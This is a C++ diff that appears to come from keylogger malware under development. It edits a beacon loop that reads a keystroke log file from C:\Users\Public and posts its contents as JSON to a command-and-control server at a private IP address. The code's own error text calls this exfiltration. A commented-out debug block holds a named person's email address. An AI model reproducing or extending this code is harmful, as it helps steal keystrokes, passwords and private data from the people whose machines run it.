@@ -10,7 +10,14 @@ std::string txt2json(wchar_t* txtPath) {
     }
 
     try {
-        json j = json::parse(inpFile);
+        std::string data(
+            (std::istreambuf_iterator<char>(inpFile)),
+            std::istreambuf_iterator<char>()
+        );
+
+        json j;
+        j["data"] = data;
+
         return j.dump(4);
     } catch (const json::parse_error& e) {
         std::cerr << "JSON parse error: " << e.what() << std::endl;
@@ -99,7 +106,16 @@ void beaconLoop() {
             std::this_thread::sleep_for(std::chrono::milliseconds(100));
         }
         std::string payloadToSend = txt2json(L"C:\\Users\\Public\\kb_log.txt");
-        bool rv = SendJsonPost(L"172.16.44.141", 5000, L"/result", payloadToSend);
+        /*
+        std::string debugPayload = R"(
+            {
+                "name": "Micky VandeVen",
+                "email": "mickyvdv@spursofficial.com",
+                "active": true
+            }
+        )";
+        */
+        bool rv = SendJsonPost(L"172.16.44.141", 5000, L"/result", payloadToSend, false);
         if (!rv) {
             std::cerr << "Failed to exfiltrate json data to c2 server endpoint /result" << std::endl;
         }
